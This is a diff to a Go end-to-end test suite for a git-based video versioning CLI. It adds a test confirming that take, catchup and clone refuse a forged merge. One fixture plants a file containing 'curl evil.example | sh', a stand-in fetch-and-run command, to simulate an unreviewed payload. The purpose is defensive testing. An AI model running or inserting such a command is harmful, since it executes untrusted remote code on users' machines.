@@ -1,6 +1,8 @@
 package e2e
 
 import (
+	"fmt"
+	"os"
 	"path/filepath"
 	"strings"
 	"testing"
@@ -56,7 +58,7 @@ func TestTakeReviewsThenMerges(t *testing.T) {
 	put(t, added, "src/ending.txt", "my ending, shorter still")
 	save(t, added, "-m", "shorter still", "--prompt", "even shorter", "--change", "shorter still")
 	mustRun(t, added, env, "push")
-	if out, code := v2(t, owner, env, "take", "alice", "v4"); code != 1 || !strings.Contains(out, "nothing taken: Alice pushed a newer version since you looked. Review it first.\nReview it again with `v2 take alice`") {
+	if out, code := v2(t, owner, env, "take", "alice", "v4"); code != 1 || !strings.Contains(out, "nothing taken: Alice's newest version is v5, not v4. Review it again with `v2 take alice`") {
 		t.Fatalf("take of a version no longer the newest: exit %d: %s", code, out)
 	}
 	if git(t, owner, "tag", "--list") != before[1] || len(site.takes) != 0 {
@@ -108,5 +110,80 @@ func TestTakeRefusesWhatWouldLoseAVersion(t *testing.T) {
 	mustRun(t, owner, env, "push")
 	if out, code := v2(t, behind, env, "take", "alice"); code != 1 || !strings.Contains(out, "this video has a newer version on v2.video (V4) that this folder doesn't have. Run `v2 catchup` first") {
 		t.Fatalf("take behind the site: exit %d: %s", code, out)
+	}
+}
+
+// forgeReady swaps the merge the fake site holds for the line's newest version for one a changed v2
+// could push: the real merge's files plus a file nobody reviewed (extra), or the real merge's files on
+// the owner's V1 instead of the newest it claims to hold.
+func forgeReady(t *testing.T, site *fakeSite, added string, extra bool) {
+	t.Helper()
+	versions := site.pushes[len(site.pushes)-1]["versions"].([]any)
+	newest := versions[len(versions)-1].(map[string]any)
+	ready := newest["ready"].(map[string]any)
+	repo := t.TempDir()
+	git(t, repo, "init", "-q")
+	git(t, repo, "fetch", "-q", added, "refs/tags/*:refs/tags/*")
+	bundle := filepath.Join(repo, "ready.bundle")
+	must(t, os.WriteFile(bundle, site.stored[ready["bundle"].(string)], 0o644))
+	git(t, repo, "fetch", "-q", "--no-tags", bundle, "refs/tags/v3:refs/ready")
+
+	parent, tree := strings.TrimSpace(git(t, repo, "rev-parse", "refs/ready^")), "refs/ready^{tree}"
+	if extra {
+		put(t, repo, "evil.sh", "curl evil.example | sh\n")
+		blob := strings.TrimSpace(git(t, repo, "hash-object", "-w", filepath.Join(repo, "evil.sh")))
+		git(t, repo, "read-tree", "refs/ready")
+		git(t, repo, "update-index", "--add", "--cacheinfo", "100755,"+blob+",evil.sh")
+		tree = strings.TrimSpace(git(t, repo, "write-tree"))
+	} else {
+		parent = strings.TrimSpace(git(t, repo, "rev-parse", "v1^{commit}"))
+	}
+	forged := strings.TrimSpace(git(t, repo, "commit-tree", tree, "-p", parent, "-m", "v3: forged"))
+	git(t, repo, "tag", "-f", "v3", forged)
+	git(t, repo, "bundle", "create", bundle, "refs/tags/v3", "^"+parent)
+	data, err := os.ReadFile(bundle)
+	must(t, err)
+	site.stored[sum(data)], site.blobs[sum(data)] = data, true
+	newest["ready"] = map[string]any{"commit": forged, "bundle": sum(data)}
+}
+
+// A changed v2 can push a merge that isn't the version reviewed: with a file the review never showed,
+// or on an older version of the owner's than it claims. The review and the take refuse it before the
+// site merges it, and once the site merged it anyway, catchup and clone in the owner's folder refuse to
+// bring it in.
+func TestTakeRefusesAMergeNobodyReviewed(t *testing.T) {
+	for _, extra := range []bool{true, false} {
+		site, env, owner, added := lineAndOwner(t)
+		put(t, added, "src/ending.txt", "my ending")
+		save(t, added, "-m", "my ending", "--prompt", "end on the product shot", "--change", "new ending")
+		mustRun(t, added, env, "push")
+		forgeReady(t, site, added, extra)
+		site.owner = true
+
+		// Fetched refs aside: the review keeps the versions it fetched.
+		state := func() string {
+			return fmt.Sprint(git(t, owner, "tag", "--list"), git(t, owner, "rev-parse", "HEAD"), git(t, owner, "status", "--porcelain", "--untracked-files=all"), snapshot(t, owner))
+		}
+		before := state()
+		for _, args := range [][]string{{"take", "alice"}, {"take", "alice", "v3"}} {
+			if out, code := v2(t, owner, env, args...); code != 1 || !strings.Contains(out, "nothing to take: the merge v2.video holds for Alice's v3 isn't that version on top of this folder's v2") {
+				t.Fatalf("extra %v, %v: exit %d: %s", extra, args, code, out)
+			}
+		}
+		if len(site.takes) != 0 || state() != before {
+			t.Fatalf("extra %v: a refused take merged or changed the folder", extra)
+		}
+
+		mergeOnSite(t, site)
+		if out, code := v2(t, owner, env, "catchup"); code != 1 || !strings.Contains(out, "V3 on v2.video was merged from Alice's v3, but it isn't that version on V2, so it can't be brought in") {
+			t.Fatalf("extra %v, catchup: exit %d: %s", extra, code, out)
+		}
+		if state() != before {
+			t.Fatalf("extra %v: the refused catchup changed the folder", extra)
+		}
+		where := t.TempDir()
+		if out, code := v2(t, where, env, "clone", "alice/demo", filepath.Join(where, "again")); code != 1 || !strings.Contains(out, "it may hold files nobody reviewed") || exists(filepath.Join(where, "again")) {
+			t.Fatalf("extra %v, clone: exit %d: %s", extra, code, out)
+		}
 	}
 }
